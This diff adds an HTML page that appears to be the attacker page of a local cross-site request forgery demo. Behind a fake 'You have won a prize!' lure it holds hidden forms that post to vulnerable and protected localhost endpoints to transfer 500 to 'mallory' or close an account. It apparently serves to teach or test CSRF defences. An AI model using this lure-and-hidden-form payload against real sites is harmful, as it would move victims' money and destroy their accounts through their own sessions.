@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <title>You have won!</title>
+</head>
+<body>
+    <h1>You have won a prize!</h1>
+    <!-- 2- The attack: hidden forms that go to the shop. The browser adds the shop's cookie by itself. -->
+    <form method="post" action="http://localhost:5902/vulnerable/transfer">
+        <input type="hidden" name="to" value="mallory">
+        <input type="hidden" name="amount" value="500">
+        <button id="vulnerable-transfer">Get my prize (vulnerable transfer)</button>
+    </form>
+    <form method="post" action="http://localhost:5902/transfer">
+        <input type="hidden" name="to" value="mallory">
+        <input type="hidden" name="amount" value="500">
+        <button id="transfer">Get my prize (protected transfer)</button>
+    </form>
+    <form method="post" action="http://localhost:5902/vulnerable/close-account">
+        <button id="vulnerable-close">Get my prize (vulnerable close)</button>
+    </form>
+    <form method="post" action="http://localhost:5902/close-account">
+        <button id="close">Get my prize (protected close)</button>
+    </form>
+</body>
+</html>
